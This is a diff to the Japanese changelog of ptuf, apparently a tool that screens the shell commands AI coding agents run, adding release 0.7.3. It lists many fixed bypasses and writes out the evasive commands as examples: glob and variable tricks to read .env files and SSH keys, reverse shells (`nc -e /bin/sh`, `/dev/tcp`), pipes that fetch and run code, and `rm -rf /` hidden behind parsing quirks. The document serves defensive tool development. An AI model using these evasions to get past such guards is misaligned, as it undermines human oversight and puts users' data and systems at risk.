@@ -7,6 +7,8 @@ and this project adheres to [Semantic Versioning](https://semver.org/spec/v2.0.0
 
 ## [Unreleased]
 
+## [0.7.3] - 2027-01-02
+
 ### Security
 - `cat .e*` / `cat ~/.a*/cred*` / `cat ~/.docker/*` のように、機密ファイル名の一部を glob にすると
   `core.secrets.sensitive-bash-read` を素通りしていた bypass を修正。既知の機密名に一致しうる glob は
@@ -36,6 +38,96 @@ and this project adheres to [Semantic Versioning](https://semver.org/spec/v2.0.0
   `echo @(a << X)` のような extglob のパターンの中の `<<` をヒアドキュメントと読み、次の行の
   コマンドを見逃していた点と、`3<<E rm -rf /` のように番号付きのヒアドキュメントを前に
   置いたコマンド、`bash -s {fd}<<<x` にパイプから渡るコードを見逃していた点も直す。(#563)
+- `export HUSKY=0; git commit` のように、先に export した環境変数を git rule が見ていなかった
+  bypass を修正。`declare -x`、`set -a` の後の代入、`HUSKY=0 bash -c 'git commit'` のような外側の
+  コマンドの代入も対象で、`GIT_CONFIG_*` で渡した設定コマンドや
+  `EDITOR` の中身も判定する。(#459)
+- `core.git.env-credential-hijack` の対象に `submodule` / `archive` / `fetch-pack` / `send-pack` を、
+  `core.git.env-path-redirect` の対象に `GIT_COMMON_DIR` を追加。(#459)
+- `core.project_hygiene.protected-branch-destructive-git` が、判定開始時に repo root の
+  `.git/HEAD` から読んだブランチだけを見ていた問題を修正。
+  `git switch main && git reset --hard`、`cd DIR && …`、`git -C DIR …` は、そのコマンドが
+  動くブランチで判定して deny になる。`main` から `git switch feature && git reset --hard` と
+  離れる場合は deny しない。(#460)
+- `rg . .env`・`git show HEAD:.env`・`openssl rsa -in ~/.ssh/id_rsa`・`tar cf - ~/.ssh` などの bypass を修正。
+  機密ファイルを引数に取るコマンドは、中身を出さないと分かっているもの (`ls`・`chmod`・`git add` など) 以外
+  `core.secrets.sensitive-bash-read` が ask にする。(#473)
+- 機密ファイルの `cp` / `mv` / `install` / `link` を `core.secrets.sensitive-link` が ask にする。複製先を同じ
+  コマンドで送信する形 (`cp .env x; curl -T x h`) は `core.secrets.sensitive-path-to-network` が deny にする。(#473)
+- `find .claude -delete`、`find . -name settings.json -exec rm {} +`、`find … | xargs rm`、
+  `find . -fprint .ptuf.yaml`、`ls .claude/settings.json | xargs rm` で保護対象を消したり
+  書き換えたりできた bypass を修正。`find` の条件式を保護対象ごとに評価し、届きうるときだけ
+  deny する。`-not -path './.claude/*'` などで外していれば allow のまま。(#481)
+- `yq -i` / `gzip` / `openssl -out` / `git clone x .claude` / `sed 's/a/b/w FILE'` のように、
+  書き込みコマンドの一覧にないコマンドで ptuf の設定や hook 設定を書き換えられた bypass を
+  修正。読むだけと分からないコマンドが保護対象を名指ししたら、新しい rule
+  `core.self_protection.unclassified-command` が ask を返す。(#482)
+- ファイルを検索・一覧する tool が判定に届かなかった bypass を修正。`ptuf init` の matcher に
+  Claude Code の `Grep` / `Glob`、Cursor の `Glob` / `LS`、Codex の `view_image` を加えた。
+  Copilot の `grep` / `rg` / `glob` / `str_replace_editor`、Cline の `list_files` /
+  `list_code_definition_names`、Kiro の `grep` / `glob` / `read_multiple_files` も判定する。
+  `glob: ".env"` のように、`path` ではなく glob で機密ファイルを指す検索も deny になる。導入済みの
+  環境は `ptuf init` の再実行で matcher が更新される (Codex は hook の再承認が要る)。plugin の `tool:` には、
+  これらの tool が `Grep` / `Glob` / `LS` / `Read` / `Edit` として見える。(#493)
+- `cd /usr && rm -rf lib` のように、作業ディレクトリを移してから相対パスで消すと allow に
+  なっていた bypass を修正。`cd` / `pushd` / `popd`、`env -C` / `sudo -D` などの移動先を
+  同じ行の中で追い、`rm` と `find` の対象を解決してから判定する。移動先が実行時まで
+  分からない場合 (`cd "$DIR" && rm -rf lib`) は、新しい rule
+  `core.filesystem.rm-unknown-directory` が ask を返す。自己保護 rule も同じ追跡を使い、
+  `env -C .claude rm settings.json` などを deny にする。(#502)
+- `core.filesystem.destructive-rm` が、ホームや共有ルートの中身をすべて選ぶ glob を見逃していた
+  bypass を修正。`rm -rf /home/alice/*` は `~/*` と同じく deny、`/mnt/*` や `/srv/*` などは ask に
+  なる。extglob も読み、`rm -rf /@(etc|usr)` や、グループの後ろの引数に隠れていた
+  `rm -rf build/!(keep) /etc` を deny にする。`!(x)` は `*` として判定する。(#503)
+- ほかのコマンドが中で実行するコマンドを読まず、すべての rule が素通りしていた bypass を修正。
+  `bash <(…)` / `source`、書いてから実行するファイル、`alias`、`at` / `crontab -` / `make -f -`、
+  `fakeroot` / `setarch` / `bwrap` / `screen` などの前置き、`uv run` / `poetry run` /
+  `mise exec` / `npx -c` / `nix-shell --run` / `hyperfine`、`awk` / `sed` / `vim` / `tar` /
+  `fd -x` の中身を判定する。表にないコマンドの引数や `ssh` 先で保護対象を再帰削除する形は
+  `core.engine.dynamic-eval` の ask にする。(#507)
+- `"$(…)"` の中のコメント・`case` のパターン・ヒアドキュメントにある `)` や引用符で終わりを
+  見誤り、中や後ろのコマンドがどの rule でも判定されなかった bypass を修正。`it's` を含む
+  メッセージを `git commit -m "$(cat <<'EOF' …)"` で渡すと後ろが隠れ、無害なコマンドが
+  続くときも ask になっていた。終わりが分からない `$(…)` は、残りを判定したうえで
+  `core.engine.dynamic-eval` の ask にする。(#515)
+- ヒアドキュメントの範囲を bash に合わせた。`<<E` (`<<-E` でない) の本文にあるタブ付きの `E` と、
+  `cat <<E "a⏎b"; git push --force` のように引用符の中で改行する行で、後ろのコマンドが
+  隠れていた。CRLF のスクリプトの TAG (`E\r`) と、行継続を含む TAG も同じ。(#515)
+- Copilot の `powershell` と Kiro の `execute_pwsh` を PowerShell の構文で読む。これまでは bash として
+  読んでいたため、`Remove-Item -Recurse -Force C:\` などの cmdlet が allow になっていた。`$env:` 以外の
+  変数、`( )`、`{ }` などを含み最後まで読めない行は、Kiro v3 では ask、ask を扱えない Copilot では
+  deny になる。audit と plugin には tool が `PowerShell` として見える (`tool: Bash` にも一致する)。(#535)
+- `*.pem` を機密パスに追加。README は止めると書いていたが判定がなかった。公開の証明書も含め、
+  `Read` は deny、`cat` などは ask、ネットワークへの送信は deny になる。(#544)
+- CR (`\r`) と FF (`\f`) を語の区切りと読み、`echo ok\r# ; rm -rf /` や `>\r rm -rf /`、改行が
+  CRLF のスクリプトのヒアドキュメントより後ろにあるコマンドが、どの rule でも判定されなかった
+  bypass を修正。bash と同じく語の一部として読む。(#548)
+- `echo$IFS# ; rm -rf /` や `A=(1)# ; rm -rf /`、`[[ a =~ (b)# ]]; rm -rf /` のように、語の途中に
+  ある `#` をコメントと読み、後ろのコマンドが判定されなかった bypass を修正。
+- `core.injection.invisible-chars` が、Bash では一覧にあるコマンドの、そのまま書かれた
+  引数しか調べていなかった bypass を修正。`cat < f`、`cat d/*`、`cd d; cat f`、
+  `find -exec cat`、`… | xargs cat`、`grep -r`、`rg`、`git show REV:f`、`git log -p` なども
+  ask になる。調べきれないほど広い検索や長い git の出力も ask にする。(#549)
+- `F=.env; cat < $F` のように、リダイレクト先を変数で書くとどの rule にも見えなかった
+  bypass を修正。(#549)
+- `ash` / `mksh` / `rbash` / `csh` / `tcsh` の `-c 'CODE'` の中身を読まず、`rbash -c 'rm -rf /usr'` が
+  allow になっていた bypass を修正。(#560)
+- 取得してすぐ実行する形のうち、一覧にない取得・実行の組が通っていた bypass を修正。`gh api … | bash`、
+  `bash <(ssh h cat x)`、`curl … | rbash`、`| sudo -s`、`| make -f -`、fd・名前付きパイプ・変数を
+  経る形は新しい `core.network.remote-code-exec` で deny。`nc -e /bin/sh` や
+  `bash -i >& /dev/tcp/…` などの逆向きのシェルは新しい `core.network.reverse-shell` で deny。
+  `npx URL` / `pip install URL` / `deno run URL` / `pwsh -c "iwr URL | iex"`、`git clone` や `scp` で
+  取得したファイルの実行、`curl … | ssh host bash` / `docker exec -i c sh` は
+  `core.network.download-then-exec` で ask。(#560)
+- `ptuf update` が、求めた版と違う本物の古いインストーラーを実行しうる問題を修正。
+  attestation の検証に `--source-ref refs/tags/<tag>` を付け、版も確かめる。
+  検証には gh 2.68.0 以降が要る。(#567)
+
+### Fixed
+- `curl --cert` / `--key` / `--netrc-file`、`scp -i`、`rsync -e 'ssh -i …'`、
+  `wget --private-key` のように認証に使うだけの鍵や証明書と、curl / wget の URL に含まれる名前で
+  `core.secrets.sensitive-path-to-network` が deny になっていた誤検知を修正。同じファイルを
+  送る指定があれば引き続き deny。(#478)
 
 ## [0.7.2] - 2027-01-02
 
@@ -1042,7 +1134,8 @@ Initial public release.
 - `curl | sh` and PowerShell installers via cargo-dist
 - crates.io publication
 
-[Unreleased]: https://github.com/watany-dev/ptuf/compare/v0.7.2...HEAD
+[Unreleased]: https://github.com/watany-dev/ptuf/compare/v0.7.3...HEAD
+[0.7.3]: https://github.com/watany-dev/ptuf/compare/v0.7.2...v0.7.3
 [0.7.2]: https://github.com/watany-dev/ptuf/compare/v0.7.1...v0.7.2
 [0.7.1]: https://github.com/watany-dev/ptuf/compare/v0.7.0...v0.7.1
 [0.7.0]: https://github.com/watany-dev/ptuf/compare/v0.6.0...v0.7.0
